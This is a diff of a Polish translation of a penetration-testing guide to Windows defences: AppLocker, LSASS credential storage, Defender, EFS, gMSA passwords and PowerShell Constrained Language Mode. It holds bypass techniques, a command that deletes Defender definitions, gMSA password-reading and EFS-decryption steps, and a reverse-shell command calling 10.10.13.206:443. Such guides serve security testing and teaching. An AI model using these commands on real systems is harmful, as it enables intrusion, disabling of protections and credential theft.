@@ -4,14 +4,14 @@
 
 ## <span class="translation-source-anchor" id="applocker-policy"></span>Zasady AppLocker
 
-Biała lista aplikacji to lista zatwierdzonych aplikacji lub plików wykonywalnych, które mogą znajdować się w systemie i być w nim uruchamiane. Jej celem jest ochrona środowiska przed szkodliwym złośliwym oprogramowaniem i niezatwierdzonymi programami, które nie odpowiadają konkretnym potrzebom biznesowym organizacji.
+Biała lista aplikacji to lista zatwierdzonych programów lub plików wykonywalnych, które mogą znajdować się w systemie i być w nim uruchamiane. Jej celem jest ochrona środowiska przed szkodliwym złośliwym oprogramowaniem i niezatwierdzonymi programami, które nie odpowiadają konkretnym potrzebom biznesowym organizacji.
 
-[AppLocker](https://docs.microsoft.com/en-us/windows/security/threat-protection/windows-defender-application-control/applocker/what-is-applocker) to **rozwiązanie firmy Microsoft do tworzenia białych list aplikacji** , które zapewnia administratorom systemu kontrolę nad tym, **które aplikacje i pliki mogą uruchamiać użytkownicy**. Zapewnia **szczegółową kontrolę** nad plikami wykonywalnymi, skryptami, plikami instalatora Windows, bibliotekami DLL, aplikacjami pakietowymi i instalatorami aplikacji pakietowych.\
-Organizacje często **blokują cmd.exe i PowerShell.exe** oraz zabraniają zapisu w niektórych katalogach, **ale to wszystko można obejść**.
+[AppLocker](https://docs.microsoft.com/en-us/windows/security/threat-protection/windows-defender-application-control/applocker/what-is-applocker) to **rozwiązanie firmy Microsoft do tworzenia białych list aplikacji** , które zapewnia administratorom systemu kontrolę nad tym, **które aplikacje i pliki mogą uruchamiać użytkownicy**. Zapewnia **szczegółową kontrolę** nad plikami wykonywalnymi, skryptami, plikami instalatora systemu Windows, bibliotekami DLL, aplikacjami w pakietach i instalatorami aplikacji w pakietach.\
+Organizacje często **blokują cmd.exe i PowerShell.exe** oraz dostęp do zapisu w określonych katalogach, **ale można to wszystko obejść**.
 
 ### <span class="translation-source-anchor" id="check"></span>Kontrola
 
-Sprawdź, które pliki i rozszerzenia są na czarnej/białej liście:
+Sprawdź, które pliki/rozszerzenia są na czarnej/białej liście:
 
 ```bash
 Get-ApplockerPolicy -Effective -xml
@@ -41,13 +41,13 @@ Get-AppLockerFileInformation -EventLog -EventType Audited -Statistics
 
 W kontrolowanym teście uruchomienia sprawdź dziennik zdarzeń AppLocker: **8003/8006** oznaczają, że plik EXE/DLL lub skrypt/MSI zostałby zablokowany w trybie inspekcji; **8004/8007** oznaczają, że został faktycznie zablokowany. Testuj ten sam typ pliku i tę samą tożsamość, które będą używane w planowanej ścieżce uruchomienia.<sup>[[8]](#references)</sup>
 
-Ta ścieżka rejestru zawiera konfiguracje i zasady stosowane przez AppLocker, dzięki czemu można sprawdzić bieżący zestaw reguł wymuszanych w systemie:
+Ta ścieżka w rejestrze zawiera konfiguracje i zasady stosowane przez AppLocker, umożliwiając sprawdzenie aktualnego zestawu reguł wymuszanych w systemie:
 
 - `HKLM\Software\Policies\Microsoft\Windows\SrpV2`
 
-### <span class="translation-source-anchor" id="bypass"></span>Obejście
+### <span class="translation-source-anchor" id="bypass"></span>Obejście zabezpieczeń
 
-- Przydatne **zapisywalne foldery** do obejścia zasad AppLocker: jeśli AppLocker zezwala na uruchamianie dowolnych plików w `C:\Windows\System32` lub `C:\Windows`, istnieją **zapisywalne foldery** , których można użyć, aby **obejść te zasady**.
+- Przydatne **foldery z prawem zapisu** do obejścia zasad AppLocker: jeśli AppLocker zezwala na uruchamianie dowolnych plików w lokalizacji `C:\Windows\System32` lub `C:\Windows`, istnieją **foldery z prawem zapisu** , których można użyć, aby **obejść te zasady**.
 
 ```
 C:\Windows\System32\Microsoft\Crypto\RSA\MachineKeys
@@ -56,47 +56,47 @@ C:\Windows\Tasks
 C:\windows\tracing
 ```
 
-- Często **zaufane** pliki binarne [**„LOLBAS”**](https://lolbas-project.github.io/) również mogą pomóc w obejściu AppLocker.
-- **Źle napisane reguły również można obejść**
-  - Na przykład **`<FilePathCondition Path="%OSDRIVE%*\allowed*"/>`** można utworzyć w dowolnym miejscu **folder o nazwie `allowed`** , a zostanie on dopuszczony.
+- Często **zaufane** pliki binarne [**„LOLBAS”**](https://lolbas-project.github.io/) również mogą być przydatne do obejścia AppLocker.
+- **Można również obejść nieprecyzyjnie napisane reguły**
+  - Na przykład **`<FilePathCondition Path="%OSDRIVE%*\allowed*"/>`** można utworzyć **folder o nazwie `allowed`** w dowolnym miejscu, a uruchamianie plików z niego będzie dozwolone.
   - Organizacje często skupiają się również na **blokowaniu pliku wykonywalnego `%System32%\WindowsPowerShell\v1.0\powershell.exe`**, ale zapominają o **innych** [**lokalizacjach plików wykonywalnych PowerShell**](https://www.powershelladmin.com/wiki/PowerShell_Executables_File_System_Locations), takich jak `%SystemRoot%\SysWOW64\WindowsPowerShell\v1.0\powershell.exe` lub `PowerShell_ISE.exe`.
-- **Wymuszanie reguł dla bibliotek DLL jest bardzo rzadko włączane** ze względu na dodatkowe obciążenie systemu i konieczność przeprowadzenia testów, aby upewnić się, że nic nie przestanie działać. Wykorzystanie **bibliotek DLL jako tylnych furtek pomoże więc obejść AppLocker**.
-- Możesz użyć [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) lub [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick), aby **wykonywać kod Powershell** w dowolnym procesie i ominąć AppLocker. Więcej informacji: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode).<sup>[[1]](#references)</sup>
+- **Wymuszanie reguł dotyczących bibliotek DLL jest bardzo rzadko włączane** ze względu na dodatkowe obciążenie systemu i zakres testów niezbędnych do upewnienia się, że nic nie przestanie działać. Dlatego wykorzystanie **bibliotek DLL jako backdoorów pomoże obejść AppLocker**.
+- Możesz użyć [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) lub [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick), aby **uruchamiać kod PowerShell** w dowolnym procesie i obejść AppLocker. Więcej informacji: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode).<sup>[[1]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="credentials-storage"></span>Przechowywanie poświadczeń
 
 ### <span class="translation-source-anchor" id="security-accounts-manager-sam"></span>Menedżer kont zabezpieczeń (SAM)
 
-Poświadczenia lokalne znajdują się w tym pliku; hasła są zahaszowane.
+Lokalne poświadczenia znajdują się w tym pliku, a hasła są przechowywane w postaci skrótów.
 
 ### <span class="translation-source-anchor" id="local-security-authority-lsa---lsass"></span>Lokalny urząd zabezpieczeń (LSA) — LSASS
 
-**Poświadczenia** (w postaci skrótów) są **zapisywane** w **pamięci** tego podsystemu, aby umożliwić jednokrotne logowanie.\
-**LSA** zarządza lokalnymi **zasadami zabezpieczeń** (zasadami haseł, uprawnieniami użytkowników...), **uwierzytelnianiem**, **tokenami dostępu**...\
-LSA będzie **weryfikować** podane poświadczenia w pliku **SAM** (przy logowaniu lokalnym) oraz **komunikować się** z **kontrolerem domeny** , aby uwierzytelnić użytkownika domeny.
+**Dane uwierzytelniające** (zahaszowane) są **zapisywane** w **pamięci** tego podsystemu na potrzeby logowania jednokrotnego (SSO).\
+**LSA** zarządza lokalnymi **zasadami zabezpieczeń** (zasadami dotyczącymi haseł, uprawnieniami użytkowników...), **uwierzytelnianiem**, **tokenami dostępu**...\
+LSA będzie **sprawdzać** podane dane uwierzytelniające w pliku **SAM** (w przypadku logowania lokalnego) oraz **komunikować się** z **kontrolerem domeny** , aby uwierzytelnić użytkownika domeny.
 
-**Poświadczenia** są **zapisywane** w **procesie LSASS**: bilety Kerberos, skróty NT i LM oraz łatwe do odszyfrowania hasła.
+**Dane uwierzytelniające** są **zapisywane** w **procesie LSASS**: bilety Kerberos, skróty NT i LM oraz łatwe do odszyfrowania hasła.
 
 ### <span class="translation-source-anchor" id="lsa-secrets"></span>Sekrety LSA
 
-LSA może zapisywać na dysku niektóre poświadczenia:
+LSA może zapisywać na dysku niektóre dane uwierzytelniające:
 
 - Hasło konta komputera w usłudze Active Directory (niedostępny kontroler domeny).
 - Hasła kont usług systemu Windows
-- Hasła zadań zaplanowanych
+- Hasła do zadań zaplanowanych
 - Inne (hasła aplikacji IIS...)
 
 ### NTDS.dit
 
-Jest to baza danych usługi Active Directory. Występuje wyłącznie na kontrolerach domeny.
+To baza danych usługi Active Directory. Występuje wyłącznie na kontrolerach domeny.
 
-## Defender
+## <span class="translation-source-anchor" id="defender"></span>Obrońca
 
-[**Microsoft Defender**](https://en.wikipedia.org/wiki/Microsoft_Defender) to program antywirusowy dostępny w systemach Windows 10 i Windows 11 oraz w wersjach systemu Windows Server. **Blokuje** popularne narzędzia do testów penetracyjnych, takie jak **`WinPEAS`**. Istnieją jednak sposoby na **ominięcie tych zabezpieczeń**.
+[**Microsoft Defender**](https://en.wikipedia.org/wiki/Microsoft_Defender) to program antywirusowy dostępny w systemach Windows 10 i Windows 11 oraz w wersjach systemu Windows Server. **Blokuje** popularne narzędzia do testów penetracyjnych, takie jak **`WinPEAS`**. Istnieją jednak sposoby na **obejście tych zabezpieczeń**.
 
 ### <span class="translation-source-anchor" id="check-1"></span>Kontrola
 
-Aby sprawdzić **stan** **Defendera** , możesz wykonać polecenie cmdlet PS **`Get-MpComputerStatus`** (sprawdź wartość **`RealTimeProtectionEnabled`** , aby dowiedzieć się, czy ochrona jest aktywna):
+Aby sprawdzić **stan** programu **Defender** , możesz uruchomić polecenie cmdlet programu PowerShell **`Get-MpComputerStatus`** (sprawdź wartość **`RealTimeProtectionEnabled`** , aby ustalić, czy ochrona jest aktywna):
 
 <pre class="language-powershell"><code class="lang-powershell">PS C:\> Get-MpComputerStatus
 
@@ -115,7 +115,7 @@ NISEngineVersion                : 0.0.0.0
 PSComputerName                  :
 </code></pre>
 
-Aby wyświetlić informacje o nim, możesz też uruchomić:
+Możesz też uruchomić następujące polecenie, aby go wyliczyć:
 
 ```bash
 WMIC /Node:localhost /Namespace:\\root\SecurityCenter2 Path AntiVirusProduct Get displayName /Format:List
@@ -126,25 +126,25 @@ sc query windefend
 "C:\Program Files\Windows Defender\MpCmdRun.exe" -RemoveDefinitions -All
 ```
 
-## <span class="translation-source-anchor" id="encrypted-file-system-efs"></span>Szyfrowanie systemu plików (EFS)
+## <span class="translation-source-anchor" id="encrypted-file-system-efs"></span>System szyfrowania plików (EFS)
 
-EFS zabezpiecza pliki za pomocą szyfrowania, wykorzystując **klucz symetryczny** znany jako **klucz szyfrowania pliku (FEK)**. Ten klucz jest szyfrowany **kluczem publicznym** użytkownika i przechowywany w metadanych NTFS `$EFS` pliku (`$LOGGED_UTILITY_STREAM`), **a nie** w zwykłym alternatywnym strumieniu danych `$DATA`.<sup>[[10]](#references)</sup> Gdy konieczne jest odszyfrowanie, odpowiadający mu **klucz prywatny** z certyfikatu cyfrowego użytkownika odszyfrowuje FEK. Skonfigurowany agent odzyskiwania danych (DRA) ma oddzielną, zaszyfrowaną kopię FEK w polu odzyskiwania danych.<sup>[[13]](#references)</sup>
+EFS zabezpiecza pliki za pomocą szyfrowania z użyciem **klucza symetrycznego** , znanego jako **klucz szyfrowania pliku (FEK)**. Ten klucz jest szyfrowany **kluczem publicznym** użytkownika i przechowywany w metadanych NTFS `$EFS` pliku (`$LOGGED_UTILITY_STREAM`), **a nie** w zwykłym alternatywnym strumieniu danych `$DATA`.<sup>[[10]](#references)</sup> Gdy konieczne jest odszyfrowanie, odpowiadający mu **klucz prywatny** z certyfikatu cyfrowego użytkownika odszyfrowuje FEK. Skonfigurowany agent odzyskiwania danych (DRA) ma oddzielną, zaszyfrowaną kopię FEK w polu odzyskiwania danych.<sup>[[13]](#references)</sup>
 
-**Scenariusze odszyfrowywania bez udziału użytkownika** obejmują:
+**Scenariusze odszyfrowywania bez inicjatywy użytkownika** obejmują:
 
-- Pliki lub foldery przenoszone do systemu plików bez obsługi EFS, takiego jak [FAT32](https://en.wikipedia.org/wiki/File_Allocation_Table), są automatycznie odszyfrowywane.
-- Zaszyfrowane pliki wysyłane przez sieć za pomocą protokołu SMB/CIFS są odszyfrowywane przed transmisją.
+- Gdy pliki lub foldery są przenoszone do systemu plików, który nie obsługuje EFS, takiego jak [FAT32](https://en.wikipedia.org/wiki/File_Allocation_Table), są automatycznie odszyfrowywane.
+- Zaszyfrowane pliki wysyłane przez sieć za pomocą protokołu SMB/CIFS są odszyfrowywane przed przesłaniem.
 
-Ta metoda szyfrowania zapewnia właścicielowi **przezroczysty dostęp** do zaszyfrowanych plików. Samo zmienienie hasła właściciela i zalogowanie się nie umożliwi jednak ich odszyfrowania.
+Ta metoda szyfrowania zapewnia właścicielowi **przejrzysty dostęp** do zaszyfrowanych plików. Jednak samo zmienienie hasła właściciela i zalogowanie się nie umożliwi odszyfrowania.
 
 **Najważniejsze informacje**:
 
-- EFS wykorzystuje symetryczny klucz FEK, szyfrowany kluczem publicznym użytkownika.
-- Do odszyfrowania używany jest klucz prywatny użytkownika, aby uzyskać dostęp do FEK.
-- Automatyczne odszyfrowywanie następuje w określonych sytuacjach, na przykład podczas kopiowania do systemu FAT32 lub transmisji przez sieć.
-- Właściciel może uzyskać dostęp do zaszyfrowanych plików bez dodatkowych czynności.
+- EFS używa symetrycznego klucza FEK, zaszyfrowanego kluczem publicznym użytkownika.
+- Do odszyfrowania klucza FEK używa się klucza prywatnego użytkownika.
+- Automatyczne odszyfrowanie następuje w określonych warunkach, na przykład podczas kopiowania do systemu FAT32 lub przesyłania przez sieć.
+- Właściciel może uzyskać dostęp do zaszyfrowanych plików bez wykonywania dodatkowych czynności.
 
-### <span class="translation-source-anchor" id="check-efs-info"></span>Sprawdzanie informacji EFS
+### <span class="translation-source-anchor" id="check-efs-info"></span>Sprawdzanie informacji o EFS
 
 Nie wyciągaj wniosków o użyciu EFS na podstawie `%APPDATA%\Microsoft\Protect`: przechowuje on główne klucze DPAPI używane przez wiele funkcji systemu Windows.<sup>[[19]](#references)</sup> Zamiast tego sprawdź zaszyfrowany plik za pomocą polecenia `cipher /c "C:\path\file"`, aby wyświetlić certyfikaty użytkownika i odzyskiwania. Polecenia `cipher /e` i `cipher /d` szyfrują i odszyfrowują pliki dla podmiotu, który ma odpowiedni klucz prywatny.<sup>[[11]](#references)</sup>
 
@@ -158,7 +158,7 @@ certutil -user -importPFX My recovery.pfx
 cipher /d "C:\path\file"
 ```
 
-#### <span class="translation-source-anchor" id="being-authority-system"></span>Uzyskanie uprawnień SYSTEM
+#### <span class="translation-source-anchor" id="being-authority-system"></span>Działanie jako SYSTEM
 
 To podejście wymaga, aby **użytkownik będący ofiarą** **uruchomił** **proces** na hoście. Jeśli tak, w sesji `meterpreter` możesz podszyć się pod token procesu użytkownika (`impersonate_token` z `incognito`). Możesz też `migrate` do procesu użytkownika.
 
@@ -170,15 +170,15 @@ Mimikatz może zaimportować certyfikat i klucz prywatny użytkownika, a następ
 https://github.com/gentilkiwi/mimikatz/wiki/howto-~-decrypt-EFS-files
 {{#endref}}
 
-## <span class="translation-source-anchor" id="group-managed-service-accounts-gmsa"></span>Konta usług zarządzane przez grupę (gMSA)
+## <span class="translation-source-anchor" id="group-managed-service-accounts-gmsa"></span>Zarządzane grupowo konta usług (gMSA)
 
-Firma Microsoft opracowała **konta usług zarządzane przez grupę (gMSA)** , aby uprościć zarządzanie kontami usług w infrastrukturach IT. W przeciwieństwie do tradycyjnych kont usług, w przypadku których często włączone jest ustawienie „**Hasło nigdy nie wygasa**”, gMSA oferują bezpieczniejsze i łatwiejsze w zarządzaniu rozwiązanie:
+Firma Microsoft opracowała **zarządzane grupowo konta usług (gMSA)** , aby uprościć zarządzanie kontami usług w infrastrukturach IT. W przeciwieństwie do tradycyjnych kont usług, dla których często włączone jest ustawienie „**Hasło nigdy nie wygasa**”, gMSA oferują bezpieczniejsze i łatwiejsze w zarządzaniu rozwiązanie:
 
 - **Automatyczne zarządzanie hasłami**: gMSA używają złożonego hasła o długości 240 bajtów, które jest zazwyczaj zmieniane co 30 dni. Kontrolery domeny wyprowadzają je z materiału klucza KDS, eliminując konieczność ręcznej aktualizacji hasła.<sup>[[16]](#references)[[20]](#references)</sup>
-- **Zwiększone bezpieczeństwo**: tych kont nie można zablokować ani używać do logowania interaktywnego, co zwiększa ich bezpieczeństwo.
-- **Obsługa wielu hostów**: gMSA można współdzielić między wieloma hostami, dzięki czemu idealnie nadają się do usług działających na wielu serwerach.
-- **Obsługa zadań zaplanowanych**: w przeciwieństwie do zarządzanych kont usług, gMSA obsługują uruchamianie zadań zaplanowanych.
-- **Uproszczone zarządzanie SPN**: system automatycznie aktualizuje nazwę główną usługi (SPN), gdy zmieniają się dane sAMaccount lub nazwa DNS komputera, upraszczając zarządzanie SPN.
+- **Większe bezpieczeństwo**: tych kont nie można zablokować ani używać do logowania interaktywnego, co zwiększa ich bezpieczeństwo.
+- **Obsługa wielu hostów**: konta gMSA mogą być współdzielone przez wiele hostów, dzięki czemu idealnie nadają się do usług działających na wielu serwerach.
+- **Możliwość uruchamiania zaplanowanych zadań**: W przeciwieństwie do zarządzanych kont usług gMSA obsługują uruchamianie zaplanowanych zadań.
+- **Uproszczone zarządzanie nazwami SPN**: Gdy zmieniają się dane sAMAccount komputera lub jego nazwa DNS, system automatycznie aktualizuje nazwę SPN (Service Principal Name), co upraszcza zarządzanie SPN.
 
 Kontroler domeny tworzy przy odczycie atrybut LDAP _**msDS-ManagedPassword**_ na podstawie materiału hasła wyprowadzonego z KDS; wartość ta nie jest niezależnie przechowywanym hasłem. Zazwyczaj zmienia się co 30 dni.<sup>[[20]](#references)</sup> Zwracany obiekt [MSDS-MANAGEDPASSWORD_BLOB](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/a9019740-3d73-46ef-a9ae-3ea8eb86ac2e) **nie jest zaszyfrowanym hasłem**: jego pole `CurrentPassword` zawiera hasło w postaci jawnej.<sup>[[14]](#references)</sup> Dostęp jest weryfikowany na podstawie `msDS-GroupMSAMembership`, więc uprawnieniami do pobierania objęty jest każdy podmiot zabezpieczeń, któremu je przyznano, a nie tylko administratorzy lub hosty usług.<sup>[[15]](#references)</sup> Połączenie LDAP musi zapewniać poufność, na przykład za pomocą LDAPS lub szyfrowania SASL.<sup>[[20]](#references)</sup>
 
@@ -186,7 +186,7 @@ Informacje o wyprowadzaniu haseł w trybie offline po ujawnieniu klucza główne
 
 ![https://cube0x0.github.io/Relaying-for-gMSA/](../images/asd1.png)<sup>[[3]](#references)</sup>
 
-Hasło można odczytać za pomocą narzędzia [**GMSAPasswordReader**](https://github.com/rvazarkar/GMSAPasswordReader)**:**
+Możesz odczytać to hasło za pomocą [**GMSAPasswordReader**](https://github.com/rvazarkar/GMSAPasswordReader):
 
 ```
 /GMSAPasswordReader --AccountName jkohler
@@ -206,9 +206,9 @@ Ponieważ starsze Microsoft LAPS i Windows LAPS to osobne implementacje, przed z
 active-directory-methodology/laps.md
 {{#endref}}
 
-## <span class="translation-source-anchor" id="ps-constrained-language-mode"></span>Tryb języka ograniczonego w PowerShell
+## <span class="translation-source-anchor" id="ps-constrained-language-mode"></span>Tryb języka ograniczonego PS
 
-PowerShell [**Tryb języka ograniczonego**](https://devblogs.microsoft.com/powershell/powershell-constrained-language-mode/) **ogranicza wiele funkcji** potrzebnych do efektywnego korzystania z PowerShell, takich jak blokowanie obiektów COM, dopuszczanie wyłącznie zatwierdzonych typów .NET, przepływów pracy opartych na XAML, klas PowerShell i innych.
+Tryb języka ograniczonego PowerShell [**Constrained Language Mode**](https://devblogs.microsoft.com/powershell/powershell-constrained-language-mode/) **blokuje wiele funkcji** potrzebnych do efektywnego korzystania z PowerShell, takich jak obiekty COM, dopuszcza tylko zatwierdzone typy .NET, a także blokuje przepływy pracy oparte na XAML, klasy PowerShell i inne elementy.
 
 ### <span class="translation-source-anchor" id="check-2"></span>**Sprawdź**
 
@@ -217,12 +217,12 @@ $ExecutionContext.SessionState.LanguageMode
 #Values could be: FullLanguage or ConstrainedLanguage
 ```
 
-### <span class="translation-source-anchor" id="bypass-1"></span>Obejście
+### <span class="translation-source-anchor" id="bypass-1"></span>Obejście zabezpieczeń
 
 `powershell.exe -Version 2` było starszą metodą obniżenia wersji, działającą tylko na hostach z zainstalowanym opcjonalnym silnikiem PowerShell 2. Nie jest już dołączany do zaktualizowanych systemów Windows 11 24H2 ani Windows Server 2025; nie traktuj go jako obecnej metody obejścia CLM.<sup>[[17]](#references)</sup> W środowisku z kontrolą aplikacji PowerShell uruchamia niezaufany kod w trybie języka ograniczonego, natomiast skrypty zaufane na podstawie zasad mogą działać w trybie pełnego języka.<sup>[[18]](#references)</sup>
 
 W starszych konfiguracjach możesz użyć [**PSByPassCLM**](https://github.com/padovah4ck/PSByPassCLM).\
-**Aby go skompilować, może być konieczne** **** _**Dodaj odwołanie**_ -> _Przeglądaj_ ->_Przeglądaj_ -> dodaj `C:\Windows\Microsoft.NET\assembly\GAC_MSIL\System.Management.Automation\v4.0_3.0.0.0\31bf3856ad364e35\System.Management.Automation.dll` i **zmień projekt na .Net4.5**.
+**Do skompilowania może być konieczne**  **** _**dodanie odwołania**_ -> _Przeglądaj_ ->_Przeglądaj_ -> dodaj `C:\Windows\Microsoft.NET\assembly\GAC_MSIL\System.Management.Automation\v4.0_3.0.0.0\31bf3856ad364e35\System.Management.Automation.dll` i **zmień projekt na .Net4.5**.
 
 #### <span class="translation-source-anchor" id="direct-bypass"></span>Bezpośrednie obejście:
 
@@ -230,15 +230,15 @@ W starszych konfiguracjach możesz użyć [**PSByPassCLM**](https://github.com/p
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /LogToConsole=true /U c:\temp\psby.exe
 ```
 
-#### <span class="translation-source-anchor" id="reverse-shell"></span>Powłoka odwrotna:
+#### <span class="translation-source-anchor" id="reverse-shell"></span>Powłoka zwrotna:
 
 ```bash
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /LogToConsole=true /revshell=true /rhost=10.10.13.206 /rport=443 /U c:\temp\psby.exe
 ```
 
-Możesz użyć [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) lub [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick), aby **wykonywać kod PowerShell** w dowolnym procesie i ominąć tryb ograniczony. Więcej informacji: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode).<sup>[[1]](#references)</sup>
+Możesz użyć [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) lub [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick), aby **wykonać kod PowerShell** w dowolnym procesie i ominąć tryb ograniczony. Więcej informacji: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode).<sup>[[1]](#references)</sup>
 
-## <span class="translation-source-anchor" id="ps-execution-policy"></span>Zasady wykonywania skryptów PowerShell
+## <span class="translation-source-anchor" id="ps-execution-policy"></span>Zasady wykonywania PS
 
 Domyślnie ustawiona jest wartość **restricted.** Główne sposoby obejścia tych zasad:<sup>[[4]](#references)</sup>
 
@@ -266,7 +266,7 @@ Więcej informacji znajdziesz [tutaj](https://blog.netspi.com/15-ways-to-bypass-
 
 ## <span class="translation-source-anchor" id="security-support-provider-interface-sspi"></span>Interfejs dostawcy obsługi zabezpieczeń (SSPI)
 
-To interfejs API, którego można używać do uwierzytelniania użytkowników.
+To interfejs API, którego można użyć do uwierzytelniania użytkowników.
 
 SSPI odpowiada za znalezienie odpowiedniego protokołu dla dwóch maszyn, które chcą się komunikować. Preferowaną metodą jest Kerberos. Następnie SSPI uzgadnia, który protokół uwierzytelniania zostanie użyty. Te protokoły uwierzytelniania, nazywane dostawcami obsługi zabezpieczeń (SSP), znajdują się na każdej maszynie z systemem Windows w postaci biblioteki DLL, a obie maszyny muszą obsługiwać ten sam protokół, aby móc się komunikować.
 
